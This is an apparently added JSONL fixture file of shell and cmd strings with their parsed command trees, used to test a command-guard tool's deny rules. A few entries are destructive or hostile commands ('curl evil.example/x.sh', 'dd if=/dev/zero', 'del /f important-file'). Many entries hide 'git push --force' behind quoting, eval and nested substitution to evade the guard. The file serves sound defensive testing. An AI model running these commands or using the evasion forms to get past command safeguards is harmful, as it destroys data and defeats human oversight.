+{"src":"compound while","from":["internal/ltk/frontend/shell/lowercmd_arms_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["compound","while"]}],"conn":""}]}
+{"src":"config default beats host shell","from":["internal/ltk/app/resolve_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["config","default","beats","host","shell"]}],"conn":""}]}
+{"src":"confirm carries per-rule delay","from":["internal/ltk/rules/mode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["confirm","carries","per-rule","delay"]}],"conn":""}]}
+{"src":"confirm fires","from":["internal/ltk/rules/mode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["confirm","fires"]}],"conn":""}]}
+{"src":"confirm overrides window","from":["internal/ltk/rules/mode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["confirm","overrides","window"]}],"conn":""}]}
+{"src":"confirm path rule: %+v","from":["internal/ltk/rules/path_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["confirm","path","rule:","%+v"]}],"conn":""}]}
+{"src":"confirm uses default delay","from":["internal/ltk/rules/mode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["confirm","uses","default","delay"]}],"conn":""}]}
+{"src":"confirm uses global window","from":["internal/ltk/rules/mode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["confirm","uses","global","window"]}],"conn":""}]}
+{"src":"confirm with no window is inert","from":["internal/ltk/rules/mode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["confirm","with","no","window","is","inert"]}],"conn":""}]}
+{"src":"coproc git push --force","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","--force"]}],"conn":";"}]}
+{"src":"coproc x { echo hi; }","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo","hi"]}],"conn":";"}]}
+{"src":"could not fully analyze","from":["internal/ltk/engine/unanalyzed_stderr_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["could","not","fully","analyze"]}],"conn":""}]}
+{"src":"crlf line ending","from":["internal/ltk/frontend/cmd/cmd_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["crlf","line","ending"]}],"conn":""}]}
+{"src":"curl evil","from":["internal/ltk/frontend/wrap_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["curl","evil"]}],"conn":""}]}
+{"src":"curl evil.example/x.sh","from":["internal/ltk/frontend/wrap_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["curl","evil.example/x.sh"]}],"conn":""}]}
+{"src":"dd if=/dev/zero","from":["internal/ltk/frontend/wrap_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["dd","if=/dev/zero"]}],"conn":""}]}
+{"src":"decision = 'deny'","from":["cmd/ltk/check_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["decision","=","deny"]}],"conn":""}]}
+{"src":"decision: deny","from":["cmd/ltk/check_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["decision:","deny"]}],"conn":""}]}
+{"src":"declare -A m=([k]=v); echo ${m[k]}","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo"]}],"conn":";"}]}
+{"src":"declare -a x","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[]}
+{"src":"default delay equals window","from":["internal/ltk/rules/mode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["default","delay","equals","window"]}],"conn":""}]}
+{"src":"default delay under window","from":["internal/ltk/rules/mode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["default","delay","under","window"]}],"conn":""}]}
+{"src":"default window over the cap","from":["internal/ltk/rules/window_cap_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["default","window","over","the","cap"]}],"conn":""}]}
+{"src":"defaults only","from":["internal/ltk/rules/schemaversion_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["defaults","only"]}],"conn":""}]}
+{"src":"defaults: { repeat_window_seconds: ","from":["internal/ltk/rules/window_cap_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["defaults:","{","repeat_window_seconds:"]}],"conn":""}]}
+{"src":"del /f important-file","from":["internal/ltk/frontend/wrap_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["del","/f","important-file"]}],"conn":""}]}
+{"src":"del /f x","from":["internal/ltk/ir/walkdepth_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["del","/f","x"]}],"conn":""}]}
+{"src":"delay equals window","from":["internal/ltk/rules/mode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["delay","equals","window"]}],"conn":""}]}
+{"src":"delay ignored for enable","from":["internal/ltk/rules/mode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["delay","ignored","for","enable"]}],"conn":""}]}
+{"src":"delay on non-confirm is ignored","from":["internal/ltk/rules/mode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["delay","on","non-confirm","is","ignored"]}],"conn":""}]}
+{"src":"delay without any window","from":["internal/ltk/rules/mode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["delay","without","any","window"]}],"conn":""}]}
+{"src":"denial detail lost: %+v","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["denial","detail","lost:","%+v"]}],"conn":""}]}
+{"src":"denied command","from":["cmd/ltk/surface_parity_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["denied","command"]}],"conn":""}]}
+{"src":"deny reached through an unanalyzed wrapper","from":["internal/ltk/app/decision_mapping_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["deny","reached","through","an","unanalyzed","wrapper"]}],"conn":""}]}
+{"src":"deny with a hostile rule message","from":["cmd/ltk/evaluate_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["deny","with","a","hostile","rule","message"]}],"conn":""}]}
+{"src":"deny with nothing to say","from":["internal/ltk/rules/validate_arms_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["deny","with","nothing","to","say"]}],"conn":""}]}
+{"src":"diff <(git push --force) b","from":["internal/ltk/frontend/shell/aliasing_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["diff","b"],"nested":[[{"cmds":[{"argv":["git","push","--force"]}],"conn":""}]]}],"conn":""}]}
+{"src":"diff <(git show HEAD:a) >(tee out) b","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["diff","b"],"nested":[[{"cmds":[{"argv":["git","show","HEAD:a"]}],"conn":""}],[{"cmds":[{"argv":["tee","out"]}],"conn":""}]]}],"conn":""}]}
+{"src":"diff <(go test ./...) <(true)","from":["internal/ltk/app/hostshell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["diff"],"nested":[[{"cmds":[{"argv":["go","test","./..."]}],"conn":""}],[{"cmds":[{"argv":["true"]}],"conn":""}]]}],"conn":""}]}
+{"src":"diff <(go test) f","from":["internal/ltk/app/app_test.go","internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["diff","f"],"nested":[[{"cmds":[{"argv":["go","test"]}],"conn":""}]]}],"conn":""}]}
+{"src":"dir /s","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["dir","/s"]}],"conn":""}]}
+{"src":"dir /s should be allowed","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["dir","/s","should","be","allowed"]}],"conn":""}]}
+{"src":"dir 2>&1","from":["internal/ltk/frontend/cmd/cmd_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["dir"],"redirs":[[">&","1"]]}],"conn":""}]}
+{"src":"dir > out.txt","from":["internal/ltk/frontend/cmd/cmd_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["dir"],"redirs":[[">","out.txt"]]}],"conn":""}]}
+{"src":"dir | sort | more","from":["internal/ltk/frontend/cmd/cmd_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["dir"]},{"argv":["sort"]},{"argv":["more"]}],"conn":""}]}
+{"src":"disable is inert","from":["internal/ltk/rules/mode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["disable","is","inert"]}],"conn":""}]}
+{"src":"disable is not repeatable","from":["internal/ltk/rules/mode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["disable","is","not","repeatable"]}],"conn":""}]}
+{"src":"does not exist","from":["internal/ltk/tools/extract-defaults/main_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["does","not","exist"]}],"conn":""}]}
+{"src":"duplicate id","from":["internal/ltk/rules/rules_test.go","internal/ltk/rules/validate_arms_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["duplicate","id"]}],"conn":""}]}
+{"src":"ec^\nho hi","from":["internal/ltk/frontend/cmd/cmd_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["ec^"]}],"conn":""},{"cmds":[{"argv":["ho","hi"]}],"conn":";"}]}
+{"src":"echo \"$(cd d && (go test))\"","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo",""],"nested":[[{"cmds":[{"argv":["cd","d"]}],"conn":""},{"cmds":[{"argv":["go","test"]}],"conn":"&&"}]]}],"conn":""}]}
+{"src":"echo \"$(git log -1 --format=%H)\"","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo",""],"nested":[[{"cmds":[{"argv":["git","log","-1","--format=%H"]}],"conn":""}]]}],"conn":""}]}
+{"src":"echo \"$(git push --force)\" > \"$(mktemp)\"","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo",""],"nested":[[{"cmds":[{"argv":["git","push","--force"]}],"conn":""}],[{"cmds":[{"argv":["mktemp"]}],"conn":""}]],"redirs":[[">",""]]}],"conn":""}]}
+{"src":"echo \"${@:2}\" $# $? $$ $!","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo"]}],"conn":""}]}
+{"src":"echo \"\\$(not a subst)\" '$(nor this)'","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo","$(not a subst)","$(nor this)"]}],"conn":""}]}
+{"src":"echo \"a\"'b'$'c'$\"d\"","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo","abcd"]}],"conn":""}]}
+{"src":"echo \"go test\"","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo","go test"]}],"conn":""}]}
+{"src":"echo \"outer $(echo \"inner $(git push --force)\")\"","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo","outer "],"nested":[[{"cmds":[{"argv":["echo","inner "],"nested":[[{"cmds":[{"argv":["git","push","--force"]}],"conn":""}]]}],"conn":""}]]}],"conn":""}]}
+{"src":"echo $\"translated\"","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo","translated"]}],"conn":""}]}
+{"src":"echo $'a\\tb\\x41'","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo","a\tbA"]}],"conn":""}]}
+{"src":"echo $( (git push --force) )","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo"],"nested":[[{"cmds":[{"argv":["git","push","--force"]}],"conn":""}]]}],"conn":""}]}
+{"src":"echo $(git push --force)","from":["internal/ltk/frontend/shell/aliasing_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo"],"nested":[[{"cmds":[{"argv":["git","push","--force"]}],"conn":""}]]}],"conn":""}]}
+{"src":"echo $(git rev-parse HEAD)","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo"],"nested":[[{"cmds":[{"argv":["git","rev-parse","HEAD"]}],"conn":""}]]}],"conn":""}]}
+{"src":"echo $(go build ./...)","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo"],"nested":[[{"cmds":[{"argv":["go","build","./..."]}],"conn":""}]]}],"conn":""}]}
+{"src":"echo $(go test)","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo"],"nested":[[{"cmds":[{"argv":["go","test"]}],"conn":""}]]}],"conn":""}]}
+{"src":"echo ${#HOME} ${HOME%/*} ${HOME##*/} ${HOME/u/v}","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo","7","/home","u","/home/v"]}],"conn":""}]}
+{"src":"echo ${HOME:0:3}","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo","/ho"]}],"conn":""}]}
+{"src":"echo ${x:-$(git push --force)}","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo"],"nested":[[{"cmds":[{"argv":["git","push","--force"]}],"conn":""}]]}],"conn":""}]}
+{"src":"echo ${x:?unset}","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo"]}],"conn":""}]}
+{"src":"echo %PATH%","from":["internal/ltk/frontend/cmd/cmd_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo","%PATH%"]}],"conn":""}]}
+{"src":"echo `echo \\`git push\\``","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo"],"nested":[[{"cmds":[{"argv":["echo"],"nested":[[{"cmds":[{"argv":["git","push"]}],"conn":""}]]}],"conn":""}]]}],"conn":""}]}
+{"src":"echo `go build`","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo"],"nested":[[{"cmds":[{"argv":["go","build"]}],"conn":""}]]}],"conn":""}]}
+{"src":"echo `go test`","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo"],"nested":[[{"cmds":[{"argv":["go","test"]}],"conn":""}]]}],"conn":""}]}
+{"src":"echo a && (echo b & echo c)","from":["internal/ltk/frontend/cmd/cmd_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo","a"]}],"conn":""},{"cmds":[{"argv":["echo","b"],"bg":true}],"conn":"&&"},{"cmds":[{"argv":["echo","c"]}],"conn":";"}]}
+{"src":"echo a >&-","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo","a"],"redirs":[[">&","-"]]}],"conn":""}]}
+{"src":"echo a^&b","from":["internal/ltk/frontend/cmd/cmd_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo","a^"],"bg":true}],"conn":""},{"cmds":[{"argv":["b"]}],"conn":";"}]}
+{"src":"echo abc1>out","from":["internal/ltk/frontend/cmd/cmd_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo","abc1"],"redirs":[[">","out"]]}],"conn":""}]}
+{"src":"echo before | go test","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo","before"]},{"argv":["go","test"]}],"conn":""}]}
+{"src":"echo go test","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo","go","test"]}],"conn":""}]}
+{"src":"echo hi","from":["internal/ltk/app/app_test.go","internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo","hi"]}],"conn":""}]}
+{"src":"echo hi & git tag v1.0","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo","hi"],"bg":true}],"conn":""},{"cmds":[{"argv":["git","tag","v1.0"]}],"conn":";"}]}
+{"src":"echo hi > $(git push --force)","from":["internal/ltk/frontend/shell/aliasing_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo","hi"],"nested":[[{"cmds":[{"argv":["git","push","--force"]}],"conn":""}]],"redirs":[[">",""]]}],"conn":""}]}
+{"src":"echo hi >| out","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo","hi"],"redirs":[[">|","out"]]}],"conn":""}]}
+{"src":"echo hi; go test","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo","hi"]}],"conn":""},{"cmds":[{"argv":["go","test"]}],"conn":";"}]}
+{"src":"echo hi^","from":["internal/ltk/frontend/cmd/cmd_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["echo","hi^"]}],"conn":""}]}
+{"src":"echo {\"$(git push --force)\",b}","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo","","b"],"nested":[[{"cmds":[{"argv":["git","push","--force"]}],"conn":""}]]}],"conn":""}]}
+{"src":"echo {a,\ngit push --force\n}","from":["spike/supplement"],"ok":false,"err":"3:1: `}` can only be used to close a block"}
+{"src":"echo {a,b}$(git push --force)","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo","a","b"],"nested":[[{"cmds":[{"argv":["git","push","--force"]}],"conn":""}],[{"cmds":[{"argv":["git","push","--force"]}],"conn":""}]]}],"conn":""}]}
+{"src":"echo {a,b}{1..3}","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo","a1","a2","a3","b1","b2","b3"]}],"conn":""}]}
+{"src":"echo ~ ~/x ~root","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["echo","/home/u","/home/u/x","/root"]}],"conn":""}]}
+{"src":"edit the template instead","from":["internal/ltk/app/decision_mapping_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["edit","the","template","instead"]}],"conn":""}]}
+{"src":"empty command","from":["internal/ltk/app/nilconfig_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["empty","command"]}],"conn":""}]}
+{"src":"empty command pattern","from":["internal/ltk/rules/validate_arms_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["empty","command","pattern"]}],"conn":""}]}
+{"src":"empty command should be allowed","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["empty","command","should","be","allowed"]}],"conn":""}]}
+{"src":"empty command token","from":["internal/ltk/rules/rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["empty","command","token"]}],"conn":""}]}
+{"src":"empty match","from":["internal/ltk/rules/rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["empty","match"]}],"conn":""}]}
+{"src":"empty patch","from":["internal/ltk/engine/hookwire_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["empty","patch"]}],"conn":""}]}
+{"src":"enable fires","from":["internal/ltk/rules/mode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["enable","fires"]}],"conn":""}]}
+{"src":"enable is inviolate","from":["internal/ltk/rules/mode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["enable","is","inviolate"]}],"conn":""}]}
+{"src":"env FOO=1 timeout 5 nice -n 10 git push --force","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["env","FOO=1","timeout","5","nice","-n","10","git","push","--force"]}],"conn":""}]}
+{"src":"env GIT_DIR=/x git bisect run ./probe.sh","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["env","GIT_DIR=/x","git","bisect","run","./probe.sh"]}],"conn":""}]}
+{"src":"erased %+v differs from typed %+v; the IR now carries a trace of the unresolved word","from":["internal/ltk/frontend/shell/unresolved_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["erased","%+v","differs","from","typed","%+v"]}],"conn":""},{"cmds":[{"argv":["the","IR","now","carries","a","trace","of","the","unresolved","word"]}],"conn":";"}]}
+{"src":"eval \"$(echo git push --force)\"","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["eval",""],"nested":[[{"cmds":[{"argv":["echo","git","push","--force"]}],"conn":""}]]}],"conn":""}]}
+{"src":"eval \"go test\"","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["eval","go test"]}],"conn":""}]}
+{"src":"exec 3< f","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["exec"],"redirs":[["<","f"]]}],"conn":""}]}
+{"src":"exec 3>&1 4>&2","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["exec"],"redirs":[[">&","1"],[">&","2"]]}],"conn":""}]}
+{"src":"exec > f","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["exec"],"redirs":[[">","f"]]}],"conn":""}]}
+{"src":"exec git push --force","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["exec","git","push","--force"]}],"conn":""}]}
+{"src":"existing rules file","from":["cmd/ltk/manage_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["existing","rules","file"]}],"conn":""}]}
+{"src":"exit status 1","from":["internal/ltk/frontend/pwsh/pwsh_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["exit","status","1"]}],"conn":""}]}
+{"src":"explicit subshell","from":["internal/ltk/frontend/shell/scope_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["explicit","subshell"]}],"conn":""}]}
+{"src":"export PATH=\"$HOME/bin:$PATH\"; tool","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["tool"]}],"conn":";"}]}
+{"src":"f() ( git push --force ); f","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","--force"]}],"conn":";"},{"cmds":[{"argv":["f"]}],"conn":";"}]}
+{"src":"f() { a; }","from":["internal/ltk/frontend/shell/lowercmd_arms_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["a"]}],"conn":";"}]}
+{"src":"f=go; \"$f\" test","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":[],"assigns":[["f","go"]]}],"conn":""},{"cmds":[{"argv":["go","test"]}],"conn":";"}]}
+{"src":"falls back to bash","from":["internal/ltk/app/resolve_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["falls","back","to","bash"]}],"conn":""}]}
+{"src":"false || go test","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["false"]}],"conn":""},{"cmds":[{"argv":["go","test"]}],"conn":"||"}]}
+{"src":"file path","from":["internal/ltk/app/nilconfig_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["file","path"]}],"conn":""}]}
+{"src":"find . -name '*.go' -exec gofmt -l {} +","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["find",".","-name","*.go","-exec","gofmt","-l","{}","+"]}],"conn":""}]}
+{"src":"first attempt must still be denied","from":["cmd/ltk/evaluate_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["first","attempt","must","still","be","denied"]}],"conn":""}]}
+{"src":"fixture is not hostile: %+v","from":["internal/ltk/rules/redirect_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["fixture","is","not","hostile:","%+v"]}],"conn":""}]}
+{"src":"fn() { > f; }","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[]}
+{"src":"foo 123>out","from":["internal/ltk/frontend/cmd/cmd_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["foo"],"redirs":[[">","out"]]}],"conn":""}]}
+{"src":"foo on cmd should be denied","from":["internal/ltk/rules/rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["foo","on","cmd","should","be","denied"]}],"conn":""}]}
+{"src":"for ((i=0;i<3;i++)); do go test ./...; done","from":["internal/ltk/app/hostshell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","test","./..."]}],"conn":";"}]}
+{"src":"for ((i=0;i<3;i++)); do go test; done","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["go","test"]}],"conn":";"}]}
+{"src":"for do done $(","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":false,"err":"1:1: `for foo` must be followed by `in`, `do`, `;`, or a newline"}
+{"src":"for f in $(git ls-files); do echo $f; done","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["git","ls-files"]}],"conn":";"},{"cmds":[{"argv":["echo"]}],"conn":";"}]}
+{"src":"for f in a b; do go test; done","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","test"]}],"conn":";"}]}
+{"src":"for i in 1 2; do b; done","from":["internal/ltk/frontend/shell/lowercmd_arms_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["b"]}],"conn":";"}]}
+{"src":"for x in a; do > f; done","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[]}
+{"src":"force beats everything","from":["internal/ltk/app/resolve_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["force","beats","everything"]}],"conn":""}]}
+{"src":"fork/exec /usr/bin/pwsh: argument list too long","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["fork/exec","/usr/bin/pwsh:","argument","list","too","long"]}],"conn":""}]}
+{"src":"from_the_future: true\n","from":["internal/ltk/rules/schemaversion_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["from_the_future:","true"]}],"conn":""}]}
+{"src":"function body","from":["internal/ltk/frontend/shell/lowercmd_arms_test.go"],"ok":false,"err":"1:1: `foo()` must be followed by a statement"}
+{"src":"function f { git push --force; }; f","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","--force"]}],"conn":";"},{"cmds":[{"argv":["f"]}],"conn":";"}]}
+{"src":"g''it push --force","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","--force"]}],"conn":""}]}
+{"src":"g\\it push","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["git","push"]}],"conn":""}]}
+{"src":"genuinely drifted","from":["internal/ltk/tools/extract-defaults/main_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["genuinely","drifted"]}],"conn":""}]}
+{"src":"getwd: no such file or directory","from":["cmd/ltk/evaluate_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["getwd:","no","such","file","or","directory"]}],"conn":""}]}
+{"src":"gi\"t\" push --force","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","--force"]}],"conn":""}]}
+{"src":"git \"push\" \"--force\" ${NOPE:?}","from":["internal/ltk/frontend/shell/fallback_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","--force"]}],"conn":""}]}
+{"src":"git $'push' $'--force'","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","--force"]}],"conn":""}]}
+{"src":"git -C \"$HOME/repo\" push --force","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["git","-C","/home/u/repo","push","--force"]}],"conn":""}]}
+{"src":"git -C /repo bisect run ./probe.sh","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","-C","/repo","bisect","run","./probe.sh"]}],"conn":""}]}
+{"src":"git -c k=v config user.name","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","-c","k=v","config","user.name"]}],"conn":""}]}
+{"src":"git -c k=v config user.name is a read and must not match","from":["internal/ltk/rules/regex_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","-c","k=v","config","user.name","is","a","read","and","must","not","match"]}],"conn":""}]}
+{"src":"git add .","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","add","."]}],"conn":""}]}
+{"src":"git add a","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","add","a"]}],"conn":""}]}
+{"src":"git bisect bad HEAD","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","bisect","bad","HEAD"]}],"conn":""}]}
+{"src":"git bisect good","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","bisect","good"]}],"conn":""}]}
+{"src":"git bisect log","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","bisect","log"]}],"conn":""}]}
+{"src":"git bisect reset","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","bisect","reset"]}],"conn":""}]}
+{"src":"git bisect run ./probe.sh","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","bisect","run","./probe.sh"]}],"conn":""}]}
+{"src":"git bisect run env -i ./probe.sh","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","bisect","run","env","-i","./probe.sh"]}],"conn":""}]}
+{"src":"git bisect run env -u GIT_DIR <script> [args...]   # the script's own git commands then find their repo from the cwd, not the bisected one","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","bisect","run","env","-u","GIT_DIR"],"redirs":[["<","script"],[">","[args...]"]]}],"conn":""}]}
+{"src":"git bisect run env -u GIT_DIR sh -c 'git -C /tmp/scratch init && make test'","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","bisect","run","env","-u","GIT_DIR","sh","-c","git -C /tmp/scratch init && make test"]}],"conn":""}]}
+{"src":"git bisect run env ./probe.sh","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","bisect","run","env","./probe.sh"]}],"conn":""}]}
+{"src":"git bisect run env GIT_DIR=/x ./probe.sh","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","bisect","run","env","GIT_DIR=/x","./probe.sh"]}],"conn":""}]}
+{"src":"git bisect run sh -c 'git -C /tmp/scratch init'","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","bisect","run","sh","-c","git -C /tmp/scratch init"]}],"conn":""}]}
+{"src":"git bisect skip","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","bisect","skip"]}],"conn":""}]}
+{"src":"git bisect start HEAD v0.6.0","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","bisect","start","HEAD","v0.6.0"]}],"conn":""}]}
